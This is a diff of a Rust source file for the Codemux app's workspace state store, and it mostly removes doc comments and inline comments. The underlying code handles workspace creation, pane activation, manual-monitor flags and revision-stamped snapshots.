-    /// Read through [`AppStateStore::snapshot`] and friends this map is
-    /// already *effective*: the runtime-only [`Self::manual_monitors`] flags
-    /// have been folded in (see [`apply_manual_monitors`]). Under the store's
-    /// own lock it is the raw provider-published status, which is what lets
-    /// `monitor stop` restore whatever the pane was really doing.
     #[serde(default)]
     pub pane_statuses: HashMap<String, PaneStatus>,
-    /// Panes an agent explicitly declared as monitoring, keyed by pane id with
-    /// an optional human reason ("watching CI on #482").
-    ///
-    /// The provider-agnostic half of the Monitoring status: any agent — a
-    /// terminal one, a chat one, one Codemux has no event stream for at all —
-    /// can run `codemux monitor start` and get the calm badge. Purely runtime
-    /// state: it is emitted to the frontend (the chat bar needs the reason)
-    /// but [`persistable_snapshot`] clears it before `layout.json` is written,
-    /// because a flag set by a process that died at quit describes nothing.
     #[serde(default)]
     pub manual_monitors: HashMap<String, Option<String>>,
-    /// Workspaces the user archived (closed but restorable — see
-    /// [`ArchivedWorkspaceSnapshot`]). Additive: old layout.json files
-    /// deserialize as an empty list, and persisting/emitting comes for
-    /// free because the whole snapshot is written/emitted wholesale.
     #[serde(default)]
     pub archived_workspaces: Vec<ArchivedWorkspaceSnapshot>,
     pub persistence: PersistenceSchema,
     pub config: CodemuxConfigSnapshot,
 }
 
-/// Initial chat binding published atomically with its workspace.
 #[derive(Debug, Clone, Serialize, Deserialize)]
 pub struct InitialChatPane {
     pub provider: crate::agent_provider::ProviderKind,
     pub thread_id: String,
 }
 
-/// Where an attach-in-place workspace lives and how it is labelled. See
-/// [`AppStateStore::create_remote_attach_workspace`].
 #[derive(Debug, Clone)]
 pub struct RemoteAttachWorkspace {
     pub title: String,
     pub host_id: i64,
-    /// The workspace's directory on the host.
     pub remote_cwd: String,
-    /// False for a host's home directory, which is not a checkout.
     pub is_git: bool,
     pub git_branch: Option<String>,
     pub project_root: Option<String>,
-    /// The project's checkout on the host, which env names as the root
-    /// there. A device thread's `project_root` is this computer's path, so
-    /// this is what keeps env on the device. `None` means `remote_cwd`.
     pub remote_root: Option<String>,
     pub project_uid: Option<String>,
     pub workspace_kind: Option<String>,
@@ -1296,8 +916,6 @@ pub struct RemoteAttachWorkspace {
 pub struct AppStateStore {
     inner: Mutex<AppStateSnapshot>,
     terminal_close_scope: Mutex<Option<(WorkspaceId, Option<SurfaceId>)>>,
-    // Runtime-only lookup authority, bounded by live workspace ids. Always
-    // acquire `inner` first; validation and PR publication share that lock.
     pr_lookup_authorities: Mutex<HashMap<String, Arc<()>>>,
 }
 
@@ -1309,8 +927,6 @@ impl Drop for TerminalCloseScope<'_> {
     }
 }
 
-/// Authority captured before a workspace PR lookup starts. Arc identity is a
-/// generation without counter wraparound or any serialized snapshot fields.
 #[derive(Clone)]
 pub(crate) struct WorkspacePrLookup {
     pub(crate) workspace_id: String,
@@ -1319,8 +935,6 @@ pub(crate) struct WorkspacePrLookup {
     explicit: bool,
 }
 
-/// Operation-local stored path identities, retained across mutation I/O even
-/// if the initiating workspace closes. Never serialized or globally registered.
 pub(crate) struct WorkspacePrMutationScope {
     paths: Vec<String>,
 }
@@ -1365,23 +979,12 @@ fn write_workspace_prs(workspace: &mut WorkspaceSnapshot, prs: Vec<WorkspacePr>)
     true
 }
 
-/// Outcome of an atomic lookup-and-insert
-/// ([`AppStateStore::adopt_or_create_worktree_workspace`],
-/// [`AppStateStore::open_or_create_workspace`]): either an existing live
-/// workspace already claimed the path (adopt it — do NOT run the
-/// create-side effects again), or a fresh workspace was inserted (for a
-/// worktree, with its `worktree_path` claim already stamped).
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum WorktreeWorkspaceClaim {
-    /// Id of the live workspace that already claims the path.
     Adopted(String),
-    /// Id of the freshly created workspace.
     Created(WorkspaceId),
 }
 
-/// Write the git subset onto a workspace, returning whether anything moved.
-/// Shared by the plain writer and the delta writer so both agree on exactly
-/// which fields the `WorkspaceGit` domain owns.
 fn write_workspace_git(
     snapshot: &mut AppStateSnapshot,
     workspace_id: &str,
@@ -1414,9 +1017,6 @@ fn write_workspace_git(
     true
 }
 
-/// Drop a session's pane from `pane_statuses` when it is mid-run
-/// (working/permission). Returns the pane id that was cleared, or `None` when
-/// the session has no pane or the pane was not in a transient state.
 fn clear_transient_pane_status(
     snapshot: &mut AppStateSnapshot,
     session_id: &str,
@@ -1439,11 +1039,6 @@ fn terminal_count_for_workspace(workspace: &WorkspaceSnapshot) -> usize {
     collect_terminal_sessions(&workspace.surfaces).len()
 }
 
-/// Title for a new terminal tab: the lowest "Terminal N" no tab in the
-/// workspace already uses. Counting terminal-kind tabs instead misnumbers,
-/// because Agent Chat tabs share `TabKind::Terminal` and closing a middle tab
-/// would hand out a number that is still taken. A workspace's default tab is
-/// a bare "Terminal", which reads as number 1.
 fn next_terminal_tab_title(tabs: &[TabSnapshot]) -> String {
     let used: std::collections::HashSet<usize> = tabs
         .iter()
@@ -1456,20 +1051,6 @@ fn next_terminal_tab_title(tabs: &[TabSnapshot]) -> String {
     format!("Terminal {n}")
 }
 
-/// Drop every manual-monitor flag whose pane no longer exists.
-///
-/// A flag is a claim by a live process about a specific pane, so the pane
-/// going away ends it. Closing a *pane* clears its own flag explicitly
-/// ([`AppStateStore::clear_manual_monitors_for_panes`], called from
-/// `close_pane_impl`), but closing or archiving a whole workspace removes
-/// every pane in it in one move without ever naming them — so this runs on
-/// the way out of [`AppStateStore::close_workspace`] and sweeps the lot.
-///
-/// A whole-map prune rather than a walk of the removed workspace's surfaces:
-/// it is the same handful of comparisons (the map is empty in the
-/// overwhelming majority of sessions, and holds single digits otherwise),
-/// and it cannot be defeated by some future removal path that forgets to
-/// call it with the right pane ids.
 fn prune_manual_monitors(snapshot: &mut AppStateSnapshot) {
     if snapshot.manual_monitors.is_empty() {
         return;
@@ -1491,29 +1072,6 @@ impl Default for AppStateStore {
     }
 }
 
-/// Fold the runtime-only manual-monitor flags into `pane_statuses`.
-///
-/// **The one place** the two halves of the Monitoring status meet. The
-/// automatic (Claude subagent tracker) half writes `PaneStatus::Monitoring`
-/// straight into `pane_statuses` and never touches this; the provider-agnostic
-/// half (`codemux monitor start`) only sets a flag, and this is what turns
-/// that flag into a status every reader already understands.
-///
-/// Combining on the way *out* rather than at write time is deliberate: the
-/// stored status stays the raw thing the provider published, so
-/// `codemux monitor stop` reveals whatever the pane was really doing
-/// underneath instead of having to remember it separately.
-///
-/// The ladder: `Working`/`Permission` beat the flag outright — an agent that
-/// is mid-run or blocked on the user is not "quietly watching", and a badge
-/// that hides a permission prompt is a bug with a UI. Absent / `Idle` /
-/// `Review` / `Monitoring` all report `Monitoring`.
-/// A flag whose pane has since closed is ignored (and dropped from the clone)
-/// rather than trusted: pane ids are the only thing tying a flag to anything
-/// real, and a badge on a pane that no longer exists cannot be turned off from
-/// the UI. That is a read-side guard on the *snapshot*, not a fix for the
-/// stored map — see [`prune_manual_monitors`], which is what keeps the real
-/// one bounded.
 fn apply_manual_monitors(snapshot: &mut AppStateSnapshot) {
     if snapshot.manual_monitors.is_empty() {
         return;
@@ -1586,8 +1144,6 @@ fn build_pty_hydration_plan(
 }
 
 impl AppStateStore {
-    /// Synchronous canonical admission; state -> database -> delegation journal.
-    /// Never call a state getter/mutator recursively or await in this callback.
     pub(crate) fn with_canonical_snapshot<T>(&self, f: impl FnOnce(&AppStateSnapshot) -> T) -> T {
         f(&self.inner.lock().unwrap())
     }
@@ -1597,10 +1153,6 @@ impl AppStateStore {
         snapshot
     }
 
-    /// Clone the state and stamp it with the next revision **without releasing
-    /// the lock in between**, so snapshots and deltas form one totally ordered
-    /// stream. Every emitted snapshot goes through here — including the ones
-    /// the [`EmitDebouncer`] flushes.
     pub fn stamped_snapshot(&self) -> AppStateSnapshot {
         let guard = self.inner.lock().unwrap();
         let mut snapshot = guard.clone();
@@ -1610,12 +1162,6 @@ impl AppStateStore {
         snapshot
     }
 
-    /// Clone the state and label it with the revision it *already* reflects,
-    /// consuming nothing. For reads (`get_app_state`, and through it the
-    /// renderer's resync): a fetch is not a mutation, and consuming a revision
-    /// here would punch a hole in the delta sequence the renderer checks for
-    /// contiguity. The clone can only be newer than the label it carries —
-    /// never older — which is exactly what a resync baseline needs.
     pub fn snapshot_at_current_revision(&self) -> AppStateSnapshot {
         let guard = self.inner.lock().unwrap();
         let mut snapshot = guard.clone();
@@ -1625,10 +1171,6 @@ impl AppStateStore {
         snapshot
     }
 
-    /// Run `mutate` under the state lock and, when it reports a change worth
-    /// shipping, stamp the next revision before the lock is released. That
-    /// pairing is the whole ordering guarantee: a delta at revision N reflects
-    /// the state at N, so a later snapshot at M > N supersedes it.
     fn mutate_with_delta(
         &self,
         mutate: impl FnOnce(&mut AppStateSnapshot) -> Option<AppStateDelta>,
@@ -1643,8 +1185,6 @@ impl AppStateStore {
     }
 
     pub fn replace_snapshot(&self, mut snapshot: AppStateSnapshot) {
-        // Seal legacy provenance at restore, before mutable host/pane metadata
-        // can change. Ordinary and remote shells stay independently live.
         for workspace in &mut snapshot.workspaces {
             if workspace.imported_snapshot_only.is_none() {
                 workspace.imported_snapshot_only = Some(workspace.is_local_import_snapshot_only());
@@ -1658,9 +1198,6 @@ impl AppStateStore {
         *current = snapshot;
     }
 
-    /// Remove all workspaces and sessions, keeping config intact.
-    /// Used on first launch so the splash screen shows instead of
-    /// the auto-created CWD workspace from default_app_state().
     pub fn clear_workspaces(&self) {
         let mut snapshot = self.inner.lock().unwrap();
         snapshot.workspaces.clear();
@@ -1694,31 +1231,6 @@ impl AppStateStore {
         session_id_for_pane(&surface.root, &surface.active_pane_id)
     }
 
-    /// The bookkeeping every workspace switch owes, whatever surface the
-    /// switch came in through — sidebar click, palette, keyboard jump,
-    /// control socket, or a pane/session activation that happens to live
-    /// in another workspace. Centralised so no activation path can move
-    /// `active_workspace_id` while forgetting the ledger around it:
-    ///
-    /// - Leaving a workspace counts as having visited it up to this
-    ///   moment. Without this, work the user sat and watched finish turns
-    ///   bold-unread the instant they switch away: the pane writers stamp
-    ///   `last_active_at` even while the workspace is focused, and only
-    ///   the incoming side used to move `last_visited_at`, so
-    ///   `last_active_at > last_visited_at` came out true for the one
-    ///   workspace the user had definitely seen.
-    /// - The incoming workspace's notifications are marked read, its
-    ///   badge count cleared, its active surface's Review statuses
-    ///   dropped, and its own visit stamped.
-    ///
-    /// Callers must have verified that `workspace_id` names an existing
-    /// workspace.
-    ///
-    /// Returns the [`AppStateDelta::ActiveWorkspace`] describing exactly the
-    /// writes made, so the activate path can ship it instead of a full
-    /// snapshot. Every field written here must be carried by (or implied
-    /// by) that delta — see its doc — or the renderer's copy diverges until
-    /// the next full snapshot.
     fn record_workspace_switch(snapshot: &mut AppStateSnapshot, workspace_id: &str) -> AppStateDelta {
         let previous_id = snapshot.active_workspace_id.0.clone();
         let mut previous_last_visited_at = None;
@@ -1739,7 +1251,6 @@ impl AppStateStore {
                 notification.read = true;
             }
         }
-        // Clear review statuses only for the active tab's panes (not all tabs)
         let mut cleared_review_pane_ids = Vec::new();
         if let Some(workspace) = snapshot
             .workspaces
@@ -1786,9 +1297,6 @@ impl AppStateStore {
     pub fn activate_terminal_session_with_selection(&self, session_id: &str, select: bool) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         Self::with_workspace_selection(&mut snapshot, select, |snapshot| {
-            // Locate first, mutate after: the switch bookkeeping needs the
-            // whole snapshot, so the target has to be named by index rather
-            // than held as a borrow into the workspace list.
             let mut target: Option<(usize, usize, PaneId)> = None;
             'search: for (workspace_index, workspace) in snapshot.workspaces.iter().enumerate() {
                 for (surface_index, surface) in workspace.surfaces.iter().enumerate() {
@@ -1806,11 +1314,6 @@ impl AppStateStore {
             let workspace_id = workspace.workspace_id.clone();
             workspace.active_surface_id = workspace.surfaces[surface_index].surface_id.clone();
             workspace.surfaces[surface_index].active_pane_id = pane_id;
-            // A session can be focused from another workspace (jump-to-session
-            // navigation): that is a workspace switch and owes the same visit
-            // bookkeeping as an explicit activation. Within the already-active
-            // workspace it is only a focus move — re-stamping would clear
-            // Review badges the user hasn't looked at.
             if select && snapshot.active_workspace_id != workspace_id {
                 Self::record_workspace_switch(snapshot, &workspace_id.0);
             }
@@ -1818,10 +1321,6 @@ impl AppStateStore {
         })
     }
 
-    /// Keep remote workspace mutations atomic with respect to selection too:
-    /// no snapshot or desktop activation can interleave with the mutation and
-    /// its selection preservation. Removing the desktop's workspace is the
-    /// sole exception: its normal fallback must remain valid.
     fn with_workspace_selection<T>(
         snapshot: &mut AppStateSnapshot,
         select: bool,
@@ -1841,8 +1340,6 @@ impl AppStateStore {
         result
     }
 
-    /// Record a remote visit without moving the desktop selection or marking
-    /// the desktop's current workspace as departed.
     pub fn touch_workspace(&self, workspace_id: &str) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         let Some(workspace) = snapshot
@@ -1886,12 +1383,6 @@ impl AppStateStore {
         false
     }
 
-    /// [`Self::activate_workspace`], but returning the revision-stamped
-    /// delta to ship instead of a bare "switched" flag. The mutation and the
-    /// revision stamp happen under one lock acquisition, so the delta is
-    /// ordered exactly where the switch happened in the emit stream. `None`
-    /// when `workspace_id` names no workspace (nothing was mutated, no
-    /// revision consumed).
     pub fn activate_workspace_delta(&self, workspace_id: &str) -> Option<RevisionedDelta> {
         self.mutate_with_delta(|snapshot| {
             snapshot
@@ -1902,10 +1393,6 @@ impl AppStateStore {
         })
     }
 
-    /// The cwd of one workspace, read under the lock without cloning the
-    /// whole snapshot. The activate path only needs this one string; a full
-    /// `snapshot()` there deep-clones every workspace, surface and pane tree
-    /// for it.
     pub fn workspace_cwd(&self, workspace_id: &str) -> Option<String> {
         let snapshot = self.inner.lock().unwrap();
         snapshot
@@ -1924,9 +1411,6 @@ impl AppStateStore {
             .clone()
     }
 
-    /// The only linked-issue input the active workspace background refresher
-    /// needs. Kept narrow so its five-second cadence never deep-clones pane
-    /// trees, terminal history, or unrelated workspaces.
     pub fn workspace_linked_issue_number(&self, workspace_id: &str) -> Option<u64> {
         let snapshot = self.inner.lock().unwrap();
         snapshot
@@ -1936,10 +1420,6 @@ impl AppStateStore {
             .and_then(|workspace| workspace.linked_issue.as_ref().map(|issue| issue.number))
     }
 
-    /// Read every descriptor needed to hydrate one workspace's PTYs under one
-    /// state lock. The returned value is intentionally narrow; in particular it
-    /// does not clone the workspace's pane tree after extracting session/pane
-    /// ids from it.
     pub fn pty_hydration_plan_for_workspace(
         &self,
         workspace_id: &str,
@@ -1958,9 +1438,6 @@ impl AppStateStore {
         find_workspace_id_for_session(&snapshot.workspaces, session_id).map(|id| id.0)
     }
 
-    /// Narrow one-session form used by normal pane creation. Restored
-    /// workspace hydration uses [`Self::pty_hydration_plan_for_workspace`] so
-    /// eight panes still cost one state read.
     pub fn pty_hydration_plan_for_session(
         &self,
         session_id: &str,
@@ -1977,9 +1454,6 @@ impl AppStateStore {
         (!plan.sessions.is_empty()).then_some(plan)
     }
 
-    /// Rebind a legacy terminal's pane to its journaled successor. The
-    /// caller holds the layout write lock and can hand off runtime ownership
-    /// under the same state lock before publishing the new identity.
     #[cfg(unix)]
     pub(crate) fn replace_terminal_session(
         &self,
@@ -2001,8 +1475,6 @@ impl AppStateStore {
             return Ok(false);
         };
         if workspace.host_id.is_some() {
-            // A workspace move can win before an activated replacement is
-            // applied. Preserve the device's binding to the original ID.
             return Ok(false);
         }
         let session_index = snapshot.terminal_sessions.iter()
@@ -2047,8 +1519,6 @@ impl AppStateStore {
     pub fn activate_pane_with_selection(&self, pane_id: &str, select: bool) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         Self::with_workspace_selection(&mut snapshot, select, |snapshot| {
-            // Same locate-then-mutate shape as `activate_terminal_session`,
-            // for the same borrow reason.
             let mut target: Option<(usize, usize)> = None;
             'search: for (workspace_index, workspace) in snapshot.workspaces.iter().enumerate() {
                 for (surface_index, surface) in workspace.surfaces.iter().enumerate() {
@@ -2066,8 +1536,6 @@ impl AppStateStore {
             let workspace_id = workspace.workspace_id.clone();
             workspace.active_surface_id = workspace.surfaces[surface_index].surface_id.clone();
             workspace.surfaces[surface_index].active_pane_id = PaneId(pane_id.to_string());
-            // Cross-workspace pane focus is a workspace switch; same-workspace
-            // focus is not (see `activate_terminal_session`).
             if select && snapshot.active_workspace_id != workspace_id {
                 Self::record_workspace_switch(snapshot, &workspace_id.0);
             }
@@ -2231,9 +1699,6 @@ impl AppStateStore {
         Ok(())
     }
 
-    /// Title the tab whose surface is exactly the chat pane `pane`: the
-    /// pane, its surface and its tab. A chat split into another tab's
-    /// surface keeps that tab's title.
     fn title_chat_tab_locked(
         snapshot: &mut AppStateSnapshot,
         workspace_id: &str,
@@ -2265,7 +1730,6 @@ impl AppStateStore {
         }
     }
 
-    /// [`Self::title_chat_tab_locked`] for callers outside the lock.
     pub fn title_chat_tab(&self, workspace_id: &str, pane: &PaneId, title: &str) {
         let mut snapshot = self.inner.lock().unwrap();
         Self::title_chat_tab_locked(&mut snapshot, workspace_id, pane, title);
@@ -2278,23 +1742,6 @@ impl AppStateStore {
         self.create_workspace_with_layout(cwd_path, WorkspacePresetLayout::Single)
     }
 
-    /// Title a freshly-created workspace that has nothing better to go on.
-    ///
-    /// Prefers the directory's own name (`~/projects/codemux` → `codemux`),
-    /// falling back to `Workspace {n}` only when the path has no usable
-    /// final component (filesystem root, empty path).
-    ///
-    /// Why not always `Workspace {n}`: several creation paths never get a
-    /// second chance at a name. Worktree creation overwrites the title with
-    /// its branch (`set_workspace_worktree`) and the chat surfaces rename
-    /// from the first prompt, but "Open project", "Clone", and "New project"
-    /// have no branch and no prompt — so their workspaces kept a bare
-    /// ordinal forever. The directory name is what the user picked and what
-    /// every other tool shows for the same thing.
-    ///
-    /// Callers that DO have a better name still overwrite this afterwards;
-    /// the frontend's `isDefaultWorkspaceTitle` recognises both this shape
-    /// and the legacy `Workspace {n}` so auto-naming can still upgrade it.
     fn default_workspace_title(cwd_path: &Path, workspace_index: usize) -> String {
         cwd_path
             .file_name()
@@ -2305,8 +1752,6 @@ impl AppStateStore {
             .unwrap_or_else(|| format!("Workspace {workspace_index}"))
     }
 
-    /// Create a workspace with no tabs, surfaces, or terminal sessions.
-    /// Used by "Add repository" so the empty workspace state shows.
     pub fn create_empty_workspace_at_path(&self, cwd_path: PathBuf) -> WorkspaceId {
         self.create_empty_workspace_at_path_with_selection(cwd_path, true)
     }
@@ -2322,18 +1767,10 @@ impl AppStateStore {
         })
     }
 
-    /// A fresh id for a workspace that is created later, so an admission
-    /// record can name the workspace before it exists.
     pub fn reserve_workspace_id() -> WorkspaceId {
         WorkspaceId(next_id("workspace"))
     }
 
-    /// Create the background workspace for a chat an agent started.
-    ///
-    /// It shares the parent's folder: no worktree, terminals or setup
-    /// scripts, and closing it never touches files. Project and host fields
-    /// come from the parent so the row nests under it. Idempotent on `id`,
-    /// and never changes the active workspace.
     pub fn create_chat_child_workspace(
         &self,
         id: &WorkspaceId,
@@ -2377,10 +1814,6 @@ impl AppStateStore {
         Ok(id.clone())
     }
 
-    /// Run `check` on the current state and, when it passes, fence `root`
-    /// until the returned guard drops: no chat child workspace can be
-    /// created or restored inside it meanwhile. Both happen under the state lock, so
-    /// none appears between the check and the fence.
     pub fn fence_checkout_removal(
         &self,
         root: &Path,
@@ -2392,11 +1825,6 @@ impl AppStateStore {
         Ok(CheckoutRemovalFence(root.to_path_buf()))
     }
 
-    /// Restore an archived chat child workspace with its title, project
-    /// fields and parent link. Like creation, it carries no worktree, and
-    /// refuses a folder that is gone or being deleted: both are checked
-    /// under the state lock, so a deletion either sees this workspace or
-    /// has already removed the folder.
     pub fn restore_chat_child_workspace(
         &self,
         entry: &ArchivedWorkspaceSnapshot,
@@ -2422,8 +1850,6 @@ impl AppStateStore {
                     project_uid: entry.project_uid.clone(),
                     is_git: entry.is_git,
                     git_branch: entry.git_branch.clone(),
-                    // Archiving refuses host-bound and attach-only
-                    // workspaces, so an entry never carries either.
                     host_id: None,
                     remote_cwd: None,
                     remote_root: None,
@@ -2460,9 +1886,6 @@ impl AppStateStore {
         snapshot.active_workspace_id = id;
     }
 
-    /// Body of [`Self::create_empty_workspace_at_path`], factored out so
-    /// callers that already hold the state lock (the atomic
-    /// adopt-or-create path) can insert without re-locking.
     fn create_empty_workspace_at_path_locked(
         snapshot: &mut AppStateSnapshot,
         cwd_path: PathBuf,
@@ -2474,8 +1897,6 @@ impl AppStateStore {
         )
     }
 
-    /// [`Self::create_empty_workspace_at_path_locked`] under a caller-chosen
-    /// id, so an admission record can name the workspace before it exists.
     fn create_empty_workspace_at_path_locked_with_id(
         snapshot: &mut AppStateSnapshot,
         cwd_path: PathBuf,
@@ -2570,10 +1991,6 @@ impl AppStateStore {
             is_git: true,
             title,
             workspace_type: WorkspaceType::Standard,
-            // `cwd` mirrors `worktree_path` for adopted workspaces —
-            // when the user opens the workspace, terminals get
-            // spawned in the worktree directory, same as a
-            // freshly-created worktree workspace.
             cwd: worktree_path.clone(),
             git_branch,
             git_ahead: 0,
@@ -2583,10 +2000,6 @@ impl AppStateStore {
             git_changed_files: 0,
             worktree_path: Some(worktree_path),
             project_root,
-            // Adoption lands at a worktree-style path; project_uid is
-            // stamped when the project root is (re)resolved on this
-            // device. The synced row already carries the cross-device
-            // identity from the poller.
             project_uid: None,
             workspace_kind: Some("worktree".into()),
             protected: false,
@@ -2607,42 +2020,19 @@ impl AppStateStore {
             active_tab_id: String::new(),
             active_surface_id: SurfaceId(String::new()),
             surfaces: vec![],
-            // Critical: host_id is set so the pull-back call that
-            // follows knows which device to rsync from. It will be
-            // cleared to None on successful pull.
             host_id: Some(host_id),
             remote_cwd: None,
             remote_root: None,
             attach_only: false,
             imported_snapshot_only: Some(false),
-            // Adoption is not activity. This workspace has a history — it
-            // just happened on another device — so stamping `now` would tell
-            // the idle sweep a month-old checkout is brand new, and the boot
-            // backfill could never correct it because it only fills `None`.
-            // Left unknown, the sweep declines to act until the backfill
-            // dates the pulled checkout from its own git history.
             last_active_at: None,
             last_visited_at: Some(current_time_ms_signed()),
             parent_workspace_id: None,
         });
 
-        // We deliberately do NOT set this as the active workspace.
-        // The user clicked "Pull to this device" from the overview;
-        // they should land back in the overview when the pull
-        // completes, not in a half-populated pane tree. The frontend
-        // can navigate explicitly on success if it wants.
         workspace_id
     }
 
-    /// Like [`create_synced_workspace_shell`], but for adopting a repo's
-    /// ROOT (default-branch) checkout — `workspace_kind = "main"`, no
-    /// `worktree_path`. The shell lands at `project_root`
-    /// (`~/.codemux/projects/<repo>`), NOT in the worktrees tree, so the
-    /// adopted root is classified as a genuine repo root rather than a
-    /// divergent copy. `host_id` is pre-set so the upcoming pull routes
-    /// to the right host; it's cleared on success. `protected` is left
-    /// false here and stamped once the pull lands and the root is
-    /// verified on its default branch.
     pub fn create_synced_root_shell(
         &self,
         title: String,
@@ -2692,9 +2082,6 @@ impl AppStateStore {
             remote_root: None,
             attach_only: false,
             imported_snapshot_only: Some(false),
-            // Same as [`create_synced_workspace_shell`]: an adopted root
-            // carries history from the device that made it, so it is left
-            // unknown for the backfill to date rather than faked as `now`.
             last_active_at: None,
             last_visited_at: Some(current_time_ms_signed()),
             parent_workspace_id: None,
@@ -2738,8 +2125,6 @@ impl AppStateStore {
                 remote_cwd,
                 is_git: true,
                 git_branch,
-                // A host workspace's project root, as the host reported it,
-                // so it is also the root on the host.
                 remote_root: project_root.clone(),
                 project_root,
                 project_uid,
@@ -2749,12 +2134,6 @@ impl AppStateStore {
         )
     }
 
-    /// Create the attach-in-place workspace a thread started on a device
-    /// runs in. With `initial_chat` its first pane is that thread's agent
-    /// chat, published atomically like [`Self::materialize_chat_workspace`];
-    /// without one it gets the single terminal of
-    /// [`Self::create_remote_attach_workspace`]. `select = false` keeps the
-    /// current selection.
     pub fn create_remote_workspace_with_selection(
         &self,
         spec: RemoteAttachWorkspace,
@@ -2785,8 +2164,6 @@ impl AppStateStore {
         } = spec;
         let workspace_id = WorkspaceId(next_id("workspace"));
 
-        // A chat workspace starts empty; the chat pane below becomes its
-        // first tab.
         let (tabs, active_tab_id, active_surface_id, surfaces) = if initial_chat.is_some() {
             (
                 Vec::new(),
@@ -2799,10 +2176,6 @@ impl AppStateStore {
             let session_id = SessionId(next_id("session"));
             let base_terminal_index = snapshot.terminal_sessions.len() + 1;
 
-            // A single shell session whose cwd is the host directory. The
-            // daemon-backed spawn path re-derives the effective cwd from
-            // `remote_cwd`, so this value is informational, but we keep it
-            // consistent so the UI shows the right path.
             snapshot.terminal_sessions.push(TerminalSessionSnapshot {
                 session_id: session_id.clone(),
                 daemon_unused: true,
@@ -2851,9 +2224,6 @@ impl AppStateStore {
             is_git,
             title,
             workspace_type: WorkspaceType::Standard,
-            // `cwd` is a host path that does not exist on this device. It
-            // is never used for local FS work (gated behind `attach_only`)
-            // — it's here so the workspace header shows the host directory.
             cwd: remote_cwd.clone(),
             git_branch,
             git_ahead: 0,
@@ -2899,8 +2269,6 @@ impl AppStateStore {
             .retain(|notification| notification.workspace_id != workspace_id);
 
         if let Some(chat) = initial_chat {
-            // The pane's cwd is the host path too: the provider is spawned
-            // there over SSH.
             Self::create_chat_pane_locked(
                 snapshot,
                 &workspace_id.0,
@@ -2914,10 +2282,6 @@ impl AppStateStore {
         workspace_id
     }
 
-    /// Set the repo-root `protected` flag on a workspace (used by the
-    /// adopt path to mark a freshly-pulled repo root protected without
-    /// recomputing its `project_uid`, which would diverge for
-    /// local-only repos — see `set_workspace_project_identity`).
     pub fn set_workspace_protected(&self, workspace_id: &str, protected: bool) {
         let mut snapshot = self.inner.lock().unwrap();
         if let Some(workspace) = snapshot
@@ -2946,10 +2310,6 @@ impl AppStateStore {
         self.create_workspace_with_layout_reserved(cwd_path, layout, select, None)
     }
 
-    /// Create a workspace under `reserved` (from [`Self::reserve_workspace_id`])
-    /// when given, so a receipt admitted earlier names it. Idempotent on the
-    /// id: when a workspace already holds it, nothing is created and that id
-    /// is returned.
     pub fn create_workspace_with_layout_reserved(
         &self,
         cwd_path: PathBuf,
@@ -2963,18 +2323,6 @@ impl AppStateStore {
         }
     }
 
-    /// Atomically return a live workspace for an open, or create one at
-    /// `cwd_path` under `reserved` — one acquisition of the state lock. The
-    /// workspace `reserved` already names is returned first (a retry), then
-    /// the one `probe` finds (the folder already open). With the lookup and
-    /// the insert as separate acquisitions, two concurrent opens of one
-    /// folder could both find nothing and both insert, each then starting
-    /// terminals and setup scripts in it.
-    ///
-    /// `probe` runs under the state lock: it reads the snapshot and may
-    /// resolve paths on disk, as finding an open folder does, but must not
-    /// touch this store or take any other lock. A returned workspace keeps
-    /// the focus as it is; the caller selects it.
     pub fn open_or_create_workspace<F>(
         &self,
         cwd_path: PathBuf,
@@ -3007,21 +2355,12 @@ impl AppStateStore {
         }))
     }
 
-    /// Body of [`Self::create_workspace_with_layout`], factored out so
-    /// callers that already hold the state lock (the atomic
-    /// adopt-or-create path) can insert without re-locking. The caller picks
-    /// the id: a fresh one, or one reserved before the workspace existed.
     fn create_workspace_with_layout_locked_with_id(
         snapshot: &mut AppStateSnapshot,
         cwd_path: PathBuf,
         layout: WorkspacePresetLayout,
         workspace_id: WorkspaceId,
     ) -> WorkspaceId {
-        // Empty layout short-circuits to the same shape
-        // `create_empty_workspace_at_path` produces: no tabs, no
-        // surfaces, no terminal sessions. Callers (e.g. the inline
-        // chat-worktree flow) fill the workspace with their own pane
-        // afterward via `agent_chat_create_pane`.
         if matches!(layout, WorkspacePresetLayout::Empty) {
             return Self::create_empty_workspace_at_path_locked_with_id(
                 snapshot,
@@ -3184,13 +2523,6 @@ impl AppStateStore {
         .0
     }
 
-    /// [`Self::adopt_or_create_worktree_workspace`] with explicit focus, an
-    /// optional first chat pane, and an optional `reserved` id for the new
-    /// workspace. A checkout `probe` finds is adopted and the reservation
-    /// goes unused. A reservation that already names a live workspace is
-    /// returned as adopted, so retrying under the same id never duplicates.
-    /// Returns the first terminal tab ID from the new workspace while the
-    /// creation lock is held; later tab changes cannot substitute a target.
     #[allow(clippy::too_many_arguments)]
     pub fn adopt_or_create_worktree_workspace_with_selection<F>(
         &self,
@@ -3359,11 +2691,6 @@ impl AppStateStore {
             .map(|(pane_id, _)| pane_id)
     }
 
-    /// [`create_agent_chat_pane`](Self::create_agent_chat_pane) plus a flag
-    /// telling the caller whether a pane node was actually inserted. `false`
-    /// means an existing pane already owned `thread_id` and was returned
-    /// as-is. It does NOT mean the snapshot is unchanged: reuse still
-    /// activates the pane it returns, so callers must publish either way.
     pub fn create_or_reuse_agent_chat_pane(
         &self,
         workspace_id: &str,
@@ -3416,8 +2743,6 @@ impl AppStateStore {
         }
         if let Some((tab,surface,panes)) = workspace_selection {
             if let Some(workspace) = snapshot.workspaces.iter_mut().find(|w|w.workspace_id.0==workspace_id) {
-                // A background launch must preserve selection inside the
-                // workspace too. Leave a first-ever surface selected.
                 if workspace.tabs.iter().any(|t|t.tab_id==tab) {workspace.active_tab_id=tab;}
                 if workspace.surfaces.iter().any(|s|s.surface_id==surface) {workspace.active_surface_id=surface;}
                 for (surface,pane) in panes {
@@ -3442,11 +2767,6 @@ impl AppStateStore {
             .position(|w| w.workspace_id.0 == workspace_id)
             .ok_or_else(|| format!("No workspace found for {workspace_id}"))?;
 
-        // Bind-at-create is idempotent on the thread id. Two clients sharing
-        // one backend can promote the same draft concurrently; the second
-        // call must land on the SAME pane instead of cloning it. Every
-        // surface of the workspace is searched, not just the active one: the
-        // pane may already live in another tab.
         if let Some(thread_id) = thread_id.as_deref() {
             let workspace = snapshot
                 .workspaces
@@ -3457,10 +2777,6 @@ impl AppStateStore {
                     .map(|pane_id| (surface.surface_id.clone(), pane_id))
             });
             if let Some((surface_id, existing_pane_id)) = existing {
-                // Reuse still has to put the pane on screen, exactly as the
